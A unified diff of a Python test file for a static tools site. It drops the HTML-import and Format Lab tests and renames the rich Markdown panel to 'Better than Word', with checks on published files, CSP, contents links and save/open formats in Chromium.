@@ -1,4 +1,4 @@
-"""🌐 The published site: portal links, HTML import and the lab publication (the set Dockerfile.html-import runs)."""
+"""🌐 The published site: portal links, the tools screen and the lab publication."""
 
 import importlib.util
 import json
@@ -40,29 +40,17 @@ MADE = json.loads(_RECEIPT.read_text(encoding='utf-8'))['made'] if _RECEIPT.is_f
 
 def test_stage_serves_published_static_files_verbatim():
     for name in ('api/repos.json', 'profile.json', 'projects.json',
-                 'docs/html-import.md', 'docs/evidence/browser.gif', 'docs/evidence/browser.json',
+                 'docs/evidence/browser.gif', 'docs/evidence/browser.json',
                  'docs/evidence/chat.gif', 'docs/evidence/home-screen.gif',
                  'tools/vendor/pswb/LICENSE', 'vendor/xprobe-LICENSE'):
         assert (SITE / name).read_bytes() == (ROOT / name).read_bytes(), name
     assert not (SITE / 'site.xml').exists() and not (SITE / 'site.config.json').exists()
 
 
-def test_format_lab_builds_the_markdown_workbench_with_its_relative_files():
-    if 'format-lab' not in MADE:
-        pytest.skip('Format Lab provider checkout is required')
-
-    shell = (SITE / 'tools/index.html').read_text(encoding='utf-8')
-    panel = re.search(r'<section id="format-lab"[^>]*><template>(.*?)</template>', shell, re.S)[1]
-    assert '<h1>Markdown 検証ノート</h1>' in panel
-    for relative in ('verification.md', 'docs/guide.md'):
-        assert f'href="./format-lab/{relative}"' in panel
-        assert (SITE / 'tools/format-lab' / relative).read_bytes() == (ROOT / 'docs/format-lab' / relative).read_bytes()
-    assert not (SITE / 'tools/format-lab/index.html').exists()
-
 
 def test_rich_markdown_publishes_composed_figures_and_the_original_in_one_view():
     shell = (SITE / 'tools/index.html').read_text(encoding='utf-8')
-    panel = re.search(r'<section id="rich-markdown"[^>]*><template>(.*?)</template>', shell, re.S)[1]
+    panel = re.search(r'<section id="better-than-word"[^>]*><template>(.*?)</template>', shell, re.S)[1]
     article = re.search(r'<article[^>]*id="rich-markdown-document"[^>]*>(.*)</article>', panel, re.S)[1]
     for rendered in ('<table', 'ascii-artist-checklist', 'dragowing-figure', 'ui-card', '<math',
                      'ascii-artist-grid', 'ascii-artist-card-diagram', 'data-grid-cell-label', 'data-diagram-route-label'):
@@ -92,10 +80,9 @@ def test_rich_markdown_publishes_composed_figures_and_the_original_in_one_view()
     assert "default-src 'none'; img-src 'self' data: blob:" in policy_document
     assert "form-action 'none'" in policy_document
     assert not (SITE / 'tools/rich-markdown/source.md').exists() and not (SITE / 'tools/rich-markdown/index.html').exists()
-    own = re.search(r'<template data-chrome-view="rich-markdown"[^>]*>(.*?)</template>', shell, re.S)[1]
-    assert re.findall(r'data-chrome-action="([a-z-]+)">([^<]+)<', own) == [
-        ('markdown', '📝 Markdown'), ('docx', '📄 Word'), ('pptx', '📽 PowerPoint'), ('xlsx', '📊 Excel'),
-        ('txt', '📃 TXT（原稿）'), ('csv', '🧮 CSV（最初の表）'), ('json', '🧾 JSON（最初のJSONコード）'), ('paged-html', '📄 HTML（---で改ページ）')]
+    own = re.search(r'<template data-chrome-view="better-than-word"[^>]*>(.*?)</template>', shell, re.S)[1]
+    rich = _front()._rich_markdown()
+    assert re.findall(r'data-chrome-action="([a-z0-9-]+)">([^<]+)<', own) == list(rich.SAVES.items())   # 💾 the same order as 📂
     config = json.loads(re.search(r'<script type="application/json" id="rich-markdown-config">(.*?)</script>', panel)[1])
     # Offline builds advertise no optional renderers; a wired build advertises
     # the registered grammars, not just the languages in the sample document.
@@ -110,14 +97,13 @@ def test_rich_markdown_publishes_composed_figures_and_the_original_in_one_view()
     fragments = config.pop('preset_fragments')
     assert set(fragments) == set(presets) - {'docs/rich-markdown.md'}
     assert config == {'pyodide': CHAT.RUNTIME['pyodide'], 'sources': 'rich-markdown/python.json',
-                      'saves': ['markdown', 'docx', 'pptx', 'xlsx', 'txt', 'csv', 'json', 'paged-html'], 'languages': languages,
+                      'saves': list(rich.SAVES), 'languages': languages,
                       'presets': presets}
     assert 'id="rich-markdown-workspace"' in panel and 'id="rich-markdown-conversion"' in panel
-    rich = _front()._rich_markdown()
-    declared = re.findall(r'id="rich-markdown-(file(?:-data|-code)?)"[^>]*accept="([^"]+)"', panel)
+    declared = re.findall(r'id="rich-markdown-(file(?:-[a-z0-9]+)?)"[^>]*accept="([^"]+)"', panel)
     assert declared == [(key, ",".join(formats)) for key, (_, formats) in rich.INPUT_FORMATS.items()]
     suffixes = [suffix for _, accept in declared for suffix in accept.split(",")]
-    assert len(suffixes) == len(set(suffixes)) and set(suffixes) == set(rich.TEXT_FORMATS) | {".docx"}
+    assert len(suffixes) == len(set(suffixes)) and set(suffixes) == set(rich.TEXT_FORMATS) | {".docx", ".b64", ".base64"}
     for name in ('shiki.mjs', 'temml.mjs', 'temml-bridge.mjs',
                  'shiki.LICENSE.txt', 'temml.LICENSE.txt', 'shiki.build.json', 'temml.build.json'):
         assert (SITE / 'tools/rich-markdown' / name).is_file() == summoned, name
@@ -226,7 +212,7 @@ def _contents_of(article):
 
 def test_rich_markdown_published_contents_link_only_to_ids_inside_the_document():
     shell = (SITE / 'tools/index.html').read_text(encoding='utf-8')
-    panel = re.search(r'<section id="rich-markdown"[^>]*><template>(.*?)</template>', shell, re.S)[1]
+    panel = re.search(r'<section id="better-than-word"[^>]*><template>(.*?)</template>', shell, re.S)[1]
     article = re.search(r'<article[^>]*id="rich-markdown-document"[^>]*>(.*)</article>', panel, re.S)[1]
     assert article.startswith('<details class="rich-markdown-contents"><summary>📑 目次</summary>')       # static, closed, above the document
     assert '<details class="rich-markdown-contents" open' not in article and article.index('<h1 ') > article.index('</details>')
@@ -243,7 +229,7 @@ def test_rich_markdown_published_contents_link_only_to_ids_inside_the_document()
     assert ('手順と状態を並べる', '手順と状態を並べる') in links and ('tex-で書く', 'TeX で書く') in links
     every = re.findall(r'\sid="([^"]*)"', shell)
     assert [ident for ident, _ in links if every.count(ident) != 1] == []                  # no heading id is shared with the rest of the screen
-    assert (links[0], links[-1]) == (('-リッチmarkdown', '📝 リッチMarkdown'), ('行列', '行列'))
+    assert (links[0], links[-1]) == (('-better-than-word', '📝 Better than Word'), ('行列', '行列'))
 
 
 def test_rich_markdown_contents_use_the_provider_across_raw_html():
@@ -428,7 +414,7 @@ def test_rich_markdown_blueprobe_static_and_editor_id_observations(monkeypatch):
     edited = rich.preview(typed)
     assert static == edited
     shell = (SITE / 'tools/index.html').read_text(encoding='utf-8')
-    panel = re.search(r'<section id="rich-markdown"[^>]*><template>(.*?)</template>', shell, re.S)[1]
+    panel = re.search(r'<section id="better-than-word"[^>]*><template>(.*?)</template>', shell, re.S)[1]
     published = re.search(r'<article[^>]*id="rich-markdown-document"[^>]*>(.*)</article>', panel, re.S)[1]
     expected = ['foo-2', 'foo-3', 'foo-4', 'rich-markdown-document-1', 'rich-markdown-live-1']
     # The independent published-source TOC contract above covers completeness.
@@ -591,7 +577,7 @@ def test_rich_markdown_preset_cache_reuses_toon_blocks(monkeypatch, tmp_path):
     shown = rich.preview(source)
     assert ui.page_fence_html(json.dumps([block])) in shown
     assert 'language-toon' not in shown and '<script>' not in shown
-    assert ui.parameter_controls_css() in made['tools/#rich-markdown']
+    assert ui.parameter_controls_css() in made['tools/#better-than-word']
     edited = source.replace('73', '74')
     assert 'language-toon' in rich.preview(edited)
     assert 'class="ui-params"' not in rich.preview(edited)
@@ -940,23 +926,23 @@ def test_a_tools_card_shows_its_moving_sample_and_the_picture_opens_the_tool(tmp
     assert 'data-texts=' in plain and '🧩 Sources:' in plain
     holders = [card for card in front.PORTAL if "with" in card]                 # 🗂 a card may hold tools: one card on the shelf, a #panel each
     assert [(card["id"], [tool["id"] for tool in card["with"]]) for card in holders] == [
-        ("documents", ["rich-markdown", "html-import", "format-lab", "handbook"])]
+        ("documents", ["better-than-word", "handbook"])]
     for card in front.PORTAL:                                                   # 🔗 開く → its own #panel first, then each tool it holds, by name
         own = [("開く →", f"./tools/#{card['id']}")] if "make" in card or "build" in card else []
         held = card.get('with', ())
         entry = [('開く →', f"./tools/#{held[0]['id']}")] if held else []
         assert card['links'][:len(own or entry)] == (own or entry) and (own or entry), card['id']
     tools = front.portal_tools()                                                # 🧰 every tool once, whoever shows it; no card is a tool twice
-    assert len({tool["id"] for tool in tools}) == len(tools) == 13 and len(front.PORTAL) == 10
+    assert len({tool["id"] for tool in tools}) == len(tools) == 11 and len(front.PORTAL) == 10
     assert "documents" not in {tool["id"] for tool in tools} and not any("with" in tool for card in holders for tool in card["with"])
-    assert set(holders[0]["words"]) >= {"文書生成工房", "リッチMarkdown", "HTML文書取込", "形式変換・検証"} and "テスト結果" in next(card for card in front.PORTAL if card["id"] == "chat")["words"]
+    assert set(holders[0]["words"]) >= {"文書生成工房", "Better than Word", "書き方の手引き"} and "テスト結果" in next(card for card in front.PORTAL if card["id"] == "chat")["words"]
     assert holders[0]["from"] == ("markdown", "ascii_artist", "DRAgoWing", "Ironmate", "PySaiyanWeBoo", "myon-bioinformatics")
     rows = {place["id"]: place for place in PAGES.tools_places()}               # 🚪 a held tool is a place under its own name and text
-    assert rows["rich-markdown"]["label"] == "📝 リッチMarkdown" and not {"html-import", "format-lab", "documents", "test-report"} & rows.keys()
+    assert rows["better-than-word"]["label"] == "📝 Better than Word" and not {"html-import", "format-lab", "documents", "test-report"} & rows.keys()
     assert "テスト結果" in rows["chat"]["text"]
     workshop = front.portal_card_html(holders[0])
     assert "文書生成工房" in workshop and "出どころ:" not in workshop and workshop.count("<a href=") == 1
-    assert 'href="./tools/#rich-markdown"' in workshop and "#html-import" not in workshop and "#format-lab" not in workshop
+    assert 'href="./tools/#better-than-word"' in workshop and "#html-import" not in workshop and "#format-lab" not in workshop
     titles = [card["title"] for card in front.PORTAL]                          # 🏷️ one name each: an emoji, then its words
     assert len(set(titles)) == len(titles) and all(re.fullmatch(r"\S+ \S.*", title) and not title[0].isalnum() for title in titles)
     everything = front.portal_cards(frozenset(f"tools/{key}" for key in ids))
@@ -1284,14 +1270,6 @@ def test_the_screen_carries_the_site_chrome_once_and_every_door_is_a_panel():
     screen = (SITE / PAGES.SHELL_PAGE).read_text(encoding='utf-8')                  # 🔗 an emoji a page adds for its own use: the front page's
     assert '>🔗</summary>' in (SITE / 'index.html').read_text(encoding='utf-8') and '>🔗</summary>' not in screen
     assert 'aria-label="パラレル都市"' not in screen                                 # 🧰 the screen adds none: 🚪 lists every place
-
-
-def test_html_import_keeps_its_own_csp_in_its_frame():
-    html = shell_frame('html-import')                                                     # 🖼️ framed: its CSP is its own, the screen's chrome is outside it
-    assert re.search(r"script-src 'self'; style-src 'self' 'unsafe-inline';", html), re.findall(r'script-src[^;]*;', html)
-    assert "'sha256-" not in html and "'unsafe-inline'; img-src" in html and "connect-src 'none'" in html
-    assert html.index('<base href="./html-import/">') < html.index('Content-Security-Policy')   # 🖼️ the frame's base and #link fix come before it
-    assert html.count('<script') == 2 and '<script type="module" src="/tools/html-import/extract.mjs"></script>' in html
 
 
 def test_door_to_door_in_chromium_with_a_gif():
@@ -2267,7 +2245,6 @@ def test_home_screen_tool_page_shortcuts_open_that_page_and_show_an_icon():
         for rel in ("icon", "apple-touch-icon"):
             [icon] = rel_links(page, rel)
             png_size((SITE / name).parent / icon["href"])
-    assert "img-src 'self'" in shell_frame('html-import')   # 🖼️ the framed HTML import's CSP lets images load
 
 
 def test_home_screen_every_local_link_and_asset_resolves():
@@ -2413,61 +2390,6 @@ def test_home_screen_in_chromium_with_a_gif():
     assert gif[:6] == b"GIF89a"
 
 
-# ═══ 📥 HTML import ═══════════════════════════════════════════════════════════════════════════════════════
-
-extractor = PAGES.load_module('html_snapshot', 'tools/vendor/lab/html_snapshot.py')
-CASES = json.loads((ROOT / 'tests/fixtures/html-import/cases.json').read_text(encoding='utf-8'))
-
-
-@pytest.mark.parametrize('case', CASES, ids=lambda c: c['name'])
-def test_shared_contract(case, monkeypatch):
-    def deny(*args, **kwargs):
-        raise AssertionError('fixture extraction must be offline')
-
-    monkeypatch.setattr(socket.socket, 'connect', deny)
-    if 'error' in case:
-        with pytest.raises(ValueError) as caught:
-            extractor.extract(case['html'], case['url'], case['profile'], case['selector'])
-        assert str(caught.value) == case['error']
-    else:
-        result = extractor.extract(case['html'], case['url'], case['profile'], case['selector'])
-        result.pop('tag_counts')
-        assert result == case['expected']
-
-
-def test_generated_page_is_current():
-    # Built by the site builder from this repository's source (not kept in git, not in the lock: only the generator's assets are).
-    import pysaiyanweboo as ui
-    lock = json.loads((ROOT / 'pswb-assets.lock.json').read_text(encoding='utf-8'))
-    built = PAGES.render_pages(ui)[PAGES.HTML_IMPORT].decode('utf-8')
-    mounted = shell_frame('html-import')
-    assert mounted is not None
-    # Compare the actual staged iframe body, allowing only the shell's documented link relocation.
-    body = re.search(r'<main\b[^>]*>.*?</main>', built, re.S)[0]
-    assert body.replace('href="../../docs/html-import.md"', 'target="_top" href="/docs/html-import.md"') in mounted
-    assert '<base href="./html-import/">' in mounted
-    assert 'Content-Security-Policy' in mounted
-    assert '<script type="module" src="/tools/html-import/extract.mjs"></script>' in mounted
-    assert PAGES.HTML_IMPORT not in lock['outputs'] and 'pages' not in lock
-    assert not (SITE / 'tools/html-import/index.html').exists()
-
-
-def test_fixture_oracles_are_explicit():
-    # Independent checks of the contract: not just regeneration from Python.
-    by_name = {c['name']: c for c in CASES}
-    assert by_name['article']['expected']['text'] == 'A Hello world ! Link'
-    assert by_name['multiple']['expected']['text'] == 'A nested B'
-    assert by_name['multiple']['expected']['scope_count'] == 2
-    assert by_name['main']['expected']['text'] == 'Main a b 日'
-    assert by_name['links']['expected']['links'] == [
-        {'text': 'R', 'url': 'https://example.test/r'},
-        {'text': 'X', 'url': 'https://example.test/dir/page#x'},
-        {'text': 'A', 'url': 'https://other.test/a'},
-        {'text': 'B', 'url': 'https://other.test/b'},
-    ]
-    assert by_name['whitespace']['expected']['text'] == 'A B C'
-
-
 # ═══ 💬 chat ═══════════════════════════════════════════════════════════════════════════════════════════
 
 def test_lab_ref_matches_published_source_for_both_ci_jobs():
@@ -2477,7 +2399,6 @@ def test_lab_ref_matches_published_source_for_both_ci_jobs():
     assert re.fullmatch(r"[0-9a-f]{40}", CHAT.LAB_COMMIT)
     assert refs == [CHAT.LAB_COMMIT, CHAT.LAB_COMMIT], refs
     assert not re.findall(r'path: \.test-deps/makimono\n', workflow)                    # 🪄 no flow renderer to build in CI
-    assert 'MAKIMONO' not in (ROOT / '.github/workflows/html-import.yml').read_text()     # 🐳 the Docker contract builds no lab
 
 
 CHAT = PAGES._chat()
@@ -4050,27 +3971,26 @@ def test_each_panel_brings_the_rows_it_declares_to_the_screens_header():
 
 def test_a_tools_own_formats_are_rows_of_the_headers_save_and_ironmate_writes_office():
     """💾 A card says what its tool also leaves as a file (``saves``); the screen gives that tool those rows of the header's 💾 and
-    answers them: TXT and CSV from the blocks PySaiyanWeBoo hands over, Word and Excel by Ironmate's page writer (vendored), which
-    takes PySaiyanWeBoo's blocks as they are. No Office XML is written here."""
+    answers them: CSV from the tool's own table or the blocks PySaiyanWeBoo hands over, Excel (and Word) by Ironmate's page writer
+    (vendored), which takes PySaiyanWeBoo's blocks as they are. No Office XML is written here."""
     import base64, io, random, zipfile
     import pysaiyanweboo as ui
     front = PAGES._front_module()
     saves = {tool['id']: tool['saves'] for tool in front.portal_tools() if 'saves' in tool}
-    assert saves == {'html-import': ('txt', 'docx'), 'format-lab': ('txt', 'docx'), 'heatmap': ('csv', 'xlsx')}   # 📝 rich-markdown brings its own rows
-    assert PAGES.SAVES == {'txt': '📃 TXT', 'docx': '📄 Word', 'csv': '🧮 CSV', 'xlsx': '📊 Excel'}
+    assert saves == {'heatmap': ('csv', 'xlsx')}   # 📝 Better than Word brings its own rows, the same formats as its 📂
+    assert PAGES.SAVES == {'csv': '🧮 CSV', 'xlsx': '📊 Excel'}
     page = lambda body: f'<!doctype html><html><head><title>T</title></head><body><main>{body}</main></body></html>'
-    own = ui.chrome_rows_script({'save': [{'label': '📄 Word', 'key': 'docx'}], 'settings': [{'label': '🎚 x', 'key': 'x'}]})
-    documents, answered = PAGES.save_rows(ui, {'format-lab': page('<p>a</p>'), 'html-import': page('<p>b</p>' + own), 'gif': page('<p>c</p>')})
-    assert answered == {'format-lab': ['txt', 'docx'], 'html-import': ['txt', 'docx']} and documents['gif'] == page('<p>c</p>')   # ⏸ heatmap: no rows
-    assert ui.chrome_rows_of(documents['format-lab'])['save'] == [{'label': '📃 TXT', 'key': 'txt'}, {'label': '📄 Word', 'key': 'docx'}]
-    kept = ui.chrome_rows_of(documents['html-import'])                         # a view's own declaration stays, and its own Word is not doubled
-    assert [row['key'] for row in kept['save']] == ['docx', 'txt'] and kept['settings'][0]['key'] == 'x'
-    shell = PAGES.render_shell(ui, {'tools/#format-lab': (page('<h1>原稿</h1>').encode(), None),
-                                    'tools/heatmap/index.html': (page('<p id="downloads"></p>').encode(), 'myon-bioinformatics/DRAgoWing'),
+    documents, answered = PAGES.save_rows(ui, {'heatmap': page('<p>a</p>'), 'gif': page('<p>c</p>')})
+    assert answered == {'heatmap': ['csv', 'xlsx']} and documents['gif'] == page('<p>c</p>')
+    assert ui.chrome_rows_of(documents['heatmap'])['save'] == [{'label': '🧮 CSV', 'key': 'csv'}, {'label': '📊 Excel', 'key': 'xlsx'}]
+    own = ui.chrome_rows_script({'save': [{'label': '📊 Excel', 'key': 'xlsx'}], 'settings': [{'label': '🎚 x', 'key': 'x'}]})
+    kept = ui.chrome_rows_of(PAGES.save_rows(ui, {'heatmap': page('<p>b</p>' + own)})[0]['heatmap'])   # a view's own declaration stays, not doubled
+    assert [row['key'] for row in kept['save']] == ['xlsx', 'csv'] and kept['settings'][0]['key'] == 'x'
+    shell = PAGES.render_shell(ui, {'tools/heatmap/index.html': (page('<p id="downloads"></p>').encode(), 'myon-bioinformatics/DRAgoWing'),
                                     'tools/#gif': (page('<p>🎞</p>').encode(), None)}).decode()
     config = json.loads(re.search(r'<script type="application/json" id="save-config">(.*?)</script>', shell)[1])
-    assert config == {'saves': {'format-lab': ['txt', 'docx'], 'heatmap': ['csv', 'xlsx']}, 'pyodide': CHAT.RUNTIME['pyodide'], 'sources': 'save/python.json'}
-    assert shell.count('const office = async (kind, blocks, title, saved)') == 1 and [shell.count(f'data-chrome-action="{key}"') for key in PAGES.SAVES] == [1, 1, 1, 1]
+    assert config == {'saves': {'heatmap': ['csv', 'xlsx']}, 'pyodide': CHAT.RUNTIME['pyodide'], 'sources': 'save/python.json'}
+    assert shell.count('const office = async (kind, blocks, title, saved)') == 1 and [shell.count(f'data-chrome-action="{key}"') for key in PAGES.SAVES] == [1, 1]
     plain = PAGES.render_shell(ui, {'tools/#gif': (page('<p>🎞</p>').encode(), None)}).decode()
     assert 'save-config' not in plain and 'ironlib.page_ooxml' not in plain     # a screen with no such tool carries none of it
     assert not any(mark in PAGES.SAVE_JS for mark in ('w:document', 'worksheet', '[Content_Types]')) and '"ironlib.page_ooxml", "page_file"' in PAGES.SAVE_JS
@@ -4087,11 +4007,11 @@ def test_a_tools_own_formats_are_rows_of_the_headers_save_and_ironmate_writes_of
         sys.path.remove(str(ROOT / 'vendor'))
     rng = random.Random(20261209)
     value = f'{rng.randint(1, 9) / 10 ** (digits := rng.randint(1, 9)):.{digits}f}'   # A×10^-N, as a cell shows it
-    blocks = ui.markdown_blocks('\n\n'.join(('> https://example.test/tools/#format-lab · 2026-12-09T10:00:00.000Z', '# 巻物 & *Scroll*', 'A **bold** word.',
+    blocks = ui.markdown_blocks('\n\n'.join(('> https://example.test/tools/#better-than-word · 2026-12-09T10:00:00.000Z', '# 巻物 & *Scroll*', 'A **bold** word.',
                                              '- one\n  - inner', f'| 名前 | 値 |\n| --- | --- |\n| a\\|b | {value} |', '```python\nprint(1)\n```')))
     assert [block['kind'] for block in blocks] == ['quote', 'heading', 'text', 'item', 'item', 'table', 'code']
-    word = page_ooxml.page_file('docx', blocks, '形式変換・検証', '2026-12-09T10:00:00.000Z')
-    assert word['name'] == '形式変換・検証.docx' and word['type'].endswith('wordprocessingml.document')
+    word = page_ooxml.page_file('docx', blocks, 'Better than Word', '2026-12-09T10:00:00.000Z')
+    assert word['name'] == 'Better than Word.docx' and word['type'].endswith('wordprocessingml.document')
     with zipfile.ZipFile(io.BytesIO(base64.b64decode(word['base64']))) as package:
         assert package.testzip() is None and '巻物 &amp; Scroll' in (document := package.read('word/document.xml').decode()) and 'a|b' in document
     book = page_ooxml.page_file('xlsx', [{'kind': 'table', 'rows': [['', '0', '1'], ['0', value, 'x']]}], 'ヒートマップ')
@@ -4102,19 +4022,13 @@ def test_a_tools_own_formats_are_rows_of_the_headers_save_and_ironmate_writes_of
 
 
 def test_a_tools_own_formats_are_saved_from_the_header_in_chromium_and_a_gif():
-    """💾 In Chromium: a tool on the screen and a framed one save 📃 TXT from what they show; 📄 Word is written by Ironmate in a real
-    Pyodide room (the same parts CPython writes from the blocks the row heard); a tool that offers a CSV of its own saves that as
-    🧮 CSV and, through Ironmate, as 📊 Excel. Pyodide comes from jsDelivr; CHAT_MIRROR=DIR serves it from DIR/pyodide/.
+    """💾 In Chromium: a tool that offers a CSV of its own saves that as 🧮 CSV and, through Ironmate in a real Pyodide room, as
+    📊 Excel. Pyodide comes from jsDelivr; CHAT_MIRROR=DIR serves it from DIR/pyodide/.
     Frames go to test-results/tool-saves/tool-saves-header-<UTC>.gif."""
     sync_api = pytest.importorskip('playwright.sync_api')
     ui = pytest.importorskip('pysaiyanweboo')
     import io, os, zipfile
     from btk import serve_static
-    sys.path.insert(0, str(ROOT / 'vendor'))
-    try:
-        from ironlib import page_ooxml
-    finally:
-        sys.path.remove(str(ROOT / 'vendor'))
     mirror = Path(os.environ['CHAT_MIRROR']) if os.environ.get('CHAT_MIRROR') else None
     kinds = {'.mjs': 'text/javascript', '.js': 'text/javascript', '.wasm': 'application/wasm', '.json': 'application/json'}
 
@@ -4127,17 +4041,11 @@ def test_a_tools_own_formats_are_saved_from_the_header_in_chromium_and_a_gif():
         name = url[len(CHAT.RUNTIME['pyodide']):].split('?')[0]
         return r.fulfill(path=str(mirror / 'pyodide' / name), headers={'content-type': kinds.get(Path(name).suffix, 'application/octet-stream'), 'access-control-allow-origin': '*'})
 
-    page_of = lambda body, head='': f'<!doctype html><html lang="ja"><head>{head}<title>T</title></head><body><main>{body}</main></body></html>'.encode()
+    page_of = lambda body: f'<!doctype html><html lang="ja"><head><title>T</title></head><body><main>{body}</main></body></html>'.encode()
     csv = ',0,1\r\n0,0.5,"x,y"\r\n'
     offer = ('<h1>🌡️</h1><p id="downloads"></p><script>{const a=document.createElement("a");a.download="heatmap.csv";a.textContent="heatmap.csv";'
              f'a.href=URL.createObjectURL(new Blob([{json.dumps(csv)}],{{type:"text/csv"}}));document.getElementById("downloads").append(a)}}</script>')
-    csp = '<meta http-equiv="Content-Security-Policy" content="default-src \'none\'; style-src \'unsafe-inline\'">'
-    shell = PAGES.render_shell(ui, {
-        'tools/#format-lab': (page_of('<h1>巻物 &amp; <em>Scroll</em></h1><p>A <strong>bold</strong> word.</p><table><thead><tr><th>名前</th><th>値</th></tr></thead>'
-                                         '<tbody><tr><td>a|b</td><td>0.5</td></tr></tbody></table>'), None),
-        'tools/html-import/index.html': (page_of('<h1>枠の中</h1><p>framed words</p>', csp), None),
-        'tools/heatmap/index.html': (page_of(offer), 'myon-bioinformatics/DRAgoWing')})
-    assert shell.count(b'class="ui-view-frame"') == 1                           # html-import runs in a frame; the others are on the screen
+    shell = PAGES.render_shell(ui, {'tools/heatmap/index.html': (page_of(offer), 'myon-bioinformatics/DRAgoWing')})
     saved, errors, gif = {}, [], b''
     with serve_static(SITE) as origin:
         with sync_api.sync_playwright() as playwright:
@@ -4163,30 +4071,10 @@ def test_a_tools_own_formats_are_saved_from_the_header_in_chromium_and_a_gif():
                     assert page.locator(said).text_content() == '💾 ' + download.value.suggested_filename
                     return saved[view, key][1]
 
-                page.goto(f'{origin}/tools/#format-lab')
-                page.wait_for_function("uiViews.current === 'format-lab' && document.querySelector('.ui-chrome[data-js]')")
+                page.goto(f'{origin}/tools/#heatmap')                            # 🧮 a tool with a CSV of its own
+                page.wait_for_function("uiViews.current === 'heatmap' && document.querySelector('#heatmap a[download]') && document.querySelector('.ui-chrome[data-js]')")
                 cam = ui.GifCamera(page)
                 page.click(menu + ' > summary')
-                assert page.locator(f'{menu} [data-chrome-action]:visible').evaluate_all("rows => rows.map(row => row.textContent.trim())") == ['📃 TXT', '📄 Word']
-                cam.hold(500)
-                text = save('format-lab', 'txt').decode('utf-8')
-                assert saved['format-lab', 'txt'][0] == '形式変換・検証.txt' and '\n\n巻物 & Scroll\n\nA bold word.\n\n名前\t値\na|b\t0.5\n\n' in text and text.startswith(f'{origin}/tools/#format-lab · ')   # then 📜 the site's spell
-                cam.hold(500)
-                word = save('format-lab', 'docx', wait=180000)                # 🐍 the room starts here: Pyodide, then Ironmate's writer
-                heard = page.evaluate("window.heard.docx")
-                assert [block['kind'] for block in heard['blocks']][:4] == ['quote', 'heading', 'text', 'table'] and heard['blocks'][3]['rows'] == [['名前', '値'], ['a|b', '0.5']]
-                with zipfile.ZipFile(io.BytesIO(word)) as made, zipfile.ZipFile(io.BytesIO(page_ooxml.page_bytes('docx', heard['blocks'], '形式変換・検証', heard['saved']))) as wanted:
-                    assert made.testzip() is None and made.namelist() == wanted.namelist()
-                    assert all(made.read(name) == wanted.read(name) for name in wanted.namelist())   # Pyodide wrote what CPython writes
-                    assert '巻物 &amp; Scroll' in made.read('word/document.xml').decode('utf-8')
-                cam.hold(700)
-                page.goto(f'{origin}/tools/#html-import')                        # 🖼 a framed tool hears its row inside its frame
-                page.wait_for_function("uiViews.current === 'html-import'")
-                page.frame_locator('#html-import iframe').locator('h1').wait_for()
-                assert 'framed words' in save('html-import', 'txt').decode('utf-8') and saved['html-import', 'txt'][0] == 'HTML文書取込.txt'
-                page.goto(f'{origin}/tools/#heatmap')                            # 🧮 a tool with a CSV of its own
-                page.wait_for_function("uiViews.current === 'heatmap' && document.querySelector('#heatmap a[download]')")
-                page.click(menu + ' > summary') if not page.evaluate("document.querySelector('.ui-chrome [data-menu=save]').open") else None
                 assert page.locator(f'{menu} [data-chrome-action]:visible').evaluate_all("rows => rows.map(row => row.textContent.trim())") == ['🧮 CSV', '📊 Excel']
                 cam.hold(500)
                 assert save('heatmap', 'csv').decode('utf-8') == csv and saved['heatmap', 'csv'][0] == 'ヒートマップ.csv'
@@ -4204,15 +4092,19 @@ def test_a_tools_own_formats_are_saved_from_the_header_in_chromium_and_a_gif():
     target['tool-saves-header'].write_bytes(gif)
 
 
-def test_a_tools_own_open_and_save_are_the_headers_in_chromium():
-    """📂 💾 A tool's own way in and out is the header's: 📝 リッチMarkdown takes its Markdown or Word file through 📂 (its own
-    input is out of sight) and declares its formats as rows of 💾, and 📄 HTML文書取込, a framed tool, takes its file through 📂
-    and gives its result through 💾. The tools' scripts are as they were: the header works their controls."""
+def test_better_than_word_opens_and_saves_the_same_formats_and_shows_its_layers_in_chromium_and_a_gif():
+    """📝 Better than Word in Chromium: 📂 and 💾 list the same formats in the same order (Base64 among them; 💾 adds PowerPoint and
+    Excel), its own inputs are out of sight, a Markdown file opened through 📂 is the manuscript, its 🧬 Base64 saved through 💾 opens
+    back as the same manuscript, and 🔍 中間データ by the tabs shows the page's layers in the page's place. 📗 書き方の手引き is
+    the other tab of the same group. Frames go to test-results/tools/tools-better-than-word-formats-and-layers-<UTC>.gif."""
     sync_api = pytest.importorskip('playwright.sync_api')
     ui = pytest.importorskip('pysaiyanweboo')
+    import base64
     from btk import serve_static
+    rich = _front()._rich_markdown()
     opens, saves = '.ui-chrome [data-menu="open"]', '.ui-chrome [data-menu="save"]'
-    errors = []
+    source = '# 巻物\n\nheader gave this file, see [the guide](#guide).\n\n## guide\n'
+    errors, gif = [], b''
     with serve_static(SITE) as origin:
         with sync_api.sync_playwright() as playwright:
             try:
@@ -4220,48 +4112,58 @@ def test_a_tools_own_open_and_save_are_the_headers_in_chromium():
             except Exception as exc:  # noqa: BLE001 - no browser on this machine
                 pytest.skip(f'Chromium is not installed: {exc}')
             try:
-                page = browser.new_page(viewport={'width': 640, 'height': 800})
+                page = browser.new_page(viewport={'width': 640, 'height': 800}, accept_downloads=True)
                 page.route(lambda url: not url.startswith(origin + '/'), lambda r: r.abort())
                 page.on('pageerror', lambda error: errors.append(str(error)))
-                page.goto(f'{origin}/tools/#rich-markdown')
-                page.wait_for_function("uiViews.current === 'rich-markdown' && document.querySelector('.ui-chrome[data-js]')")
-                sync_api.expect(page.locator('#rich-markdown-file')).to_be_hidden()                                 # 📂 its file is the header's to take
+                page.goto(f'{origin}/tools/#better-than-word')
+                page.wait_for_function("uiViews.current === 'better-than-word' && document.querySelector('.ui-chrome[data-js]')")
+                cam = ui.GifCamera(page)
+                for key in rich.INPUT_FORMATS:                                                                   # 📂 the header's to take
+                    sync_api.expect(page.locator(f'#rich-markdown-{key}')).to_be_hidden()
                 page.click(opens + ' > summary')
                 assert page.locator(opens + ' [data-chrome-io-row] label').all_text_contents() == [
-                    '📝 文書（.md/.markdown/.txt/.html/.htm/.docx）',
-                    '🧾 データ（.csv/.json/.jsonl/.xml/.yaml/.yml/.toml/.toon/.graphml/.gexf/.sbml/.cellml/.phyloxml/.musicxml/.ssml/.kml/.gpx/.svg/.jats/.xhtml）',
-                    '⌨️ コード・数式（.tex/.py/.js/.ts/.mathml/.mml）']
+                    f'{name}（{"/".join(formats)}）' for name, formats in rich.INPUT_FORMATS.values()]
+                cam.hold(500)
                 with page.expect_file_chooser() as chooser:
-                    page.locator(opens + ' [data-chrome-io-row] label').filter(has_text='📝 文書').click()
